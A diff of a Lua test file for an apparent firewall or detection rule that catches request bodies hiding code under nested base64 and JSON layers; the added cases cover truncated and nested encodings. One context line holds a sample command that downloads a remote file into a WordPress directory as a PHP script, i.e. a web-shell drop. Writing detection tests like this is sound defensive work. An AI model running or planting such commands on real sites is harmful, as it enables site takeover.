@@ -76,6 +76,9 @@ do
   local up = B64.encode([[{"cmd":"CURL -s -o wp-includes\/cfm-test.PHP https:\/\/example.net\/a.txt"}]])
   check((run(338, { body = "x=" .. enc(up) }) or ""):find("NESTED_SHELL_", 1, true), "331's reader gets lower case")
 end
+clean(338, { body = [[{"b":"]] .. inner:gsub("=+$", "") .. [[.tail, not base64"}]], ct = JSON }, "base64 that only starts a JSON string")
+fires(338, { body = [[{"b":"{\"c\":\"]] .. inner .. [[\"}"}]], ct = JSON }, OPENER, "JSON inside a JSON string")
+fires(338, { body = [[{"b":"]] .. inner:gsub("=+$", ""), ct = JSON }, OPENER, "a JSON string ended by the edge's cut")
 clean(338, { body = "d=" .. B64.encode("PD9waHAg") }, "too short to hold code")
 clean(338, { body = "data=" .. enc(B64.encode("<?php echo 'one layer, 438 and 304 read it, not this rule'; ?>")) }, "one layer")
 clean(338, { body = "data=" .. enc(B64.encode([[{"items":[1,2,3],"title":"Ένα προϊόν","html":"<b>x</b>"}]])) }, "a base64 JSON state")
